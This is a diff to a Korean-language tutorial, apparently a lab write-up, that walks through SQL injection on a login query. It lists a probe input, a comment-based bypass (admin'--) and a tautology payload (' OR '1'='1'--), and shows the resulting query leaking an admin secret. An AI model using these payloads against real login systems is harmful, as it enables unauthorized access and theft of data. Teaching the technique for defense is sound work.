@@ -27,7 +27,7 @@ query = "SELECT username, secret FROM users " \
 | 단계 | 입력 (username) | 서버 응답 | 해석 |
 |---|---|---|---|
 | 정상 | `admin` / 틀린 비번 | “로그인 실패” | 기준선 |
-| 탐지 | `admin'` | `unrecognized token` 오류 노출 | **구문 파괴 = 주입 가능 신호** |
+| 탐지 | `admin'` | SQL 구문 오류 노출 | **구문 파괴 = 주입 가능 신호** |
 | 우회 | `admin'--` | admin 세션 + secret 반환 | 뒤 조건을 `--`로 주석 처리 |
 | 항진식 | `' OR '1'='1'--` | admin 세션 + secret 반환 | `WHERE` 절을 항상 참으로 |
 
@@ -36,7 +36,7 @@ query = "SELECT username, secret FROM users " \
 `admin'--` 가 주입되면 서버의 쿼리는 이렇게 완성됩니다.
 
 ```sql
-SELECT username, secret FROM users WHERE username='admin'-- ' AND password='...'
+SELECT username, secret FROM users WHERE username='admin'--' AND password='...'
 ```
 
 `--` 이후는 주석. 비밀번호 비교는 통째로 사라지고, `username='admin'` 한 줄만 남아 **인증이 증발**합니다. 결과: 자격 증명 0으로 관리자 세션 + 민감 데이터(`secret`) 유출.
